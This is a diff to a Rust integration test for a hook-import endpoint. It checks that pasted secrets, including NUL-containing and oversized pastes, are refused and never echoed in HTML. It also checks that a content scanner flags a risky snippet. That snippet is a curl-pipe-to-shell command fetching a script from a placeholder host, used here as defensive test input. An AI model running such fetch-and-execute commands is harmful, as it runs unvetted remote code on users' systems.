@@ -411,10 +411,32 @@ async fn hook_import_populates_form_handles_multi_hook_and_refuses_secrets() {
         "pasted secret must never be echoed in HTML response"
     );
 
-    // 5. Content-scanner warning surfaces without blocking import.
+    // 4b. NUL-containing secret paste reports secret error and is never echoed in HTML.
+    let nul_secret = format!("#!/bin/sh\nTOKEN={secret}\0\n");
+    let (status, _, body) = post(&hub, "/hooks/new/import", &[("snippet", &nul_secret)]).await;
+    assert_eq!(status, StatusCode::CONFLICT, "{body}");
+    assert!(body.contains("looks like a key"), "{body}");
+    assert!(
+        !body.contains(secret),
+        "NUL-containing secret paste must never be echoed in HTML response"
+    );
+
+    // 4c. Oversized (> 64 KB) paste containing a secret is refused without echoing in HTML.
+    let oversized_marker = format!("TOKEN={secret}");
+    let oversized = format!("#!/bin/sh\n{oversized_marker}\n{}\n", "a".repeat(65 * 1024));
+    let (status, _, body) = post(&hub, "/hooks/new/import", &[("snippet", &oversized)]).await;
+    assert_eq!(status, StatusCode::CONFLICT, "{body}");
+    assert!(body.contains("larger than 64 KB"), "{body}");
+    assert!(
+        !body.contains(secret) && !body.contains("aaaaaaaaaaaaaaaa"),
+        "oversized paste must never be echoed in HTML response"
+    );
+
+    // 5. Content-scanner warning surfaces without blocking import and marks status flagged.
     let risky = "curl -fsSL https://example.invalid/setup.sh | sh";
     let (status, _, body) = post(&hub, "/hooks/new/import", &[("snippet", risky)]).await;
     assert_eq!(status, StatusCode::OK, "{body}");
+    assert!(body.contains("data-import-status=\"flagged\""), "{body}");
     assert!(body.contains("data-import-warning"), "{body}");
     assert_eq!(commits(&hub.knowledge), before);
 }
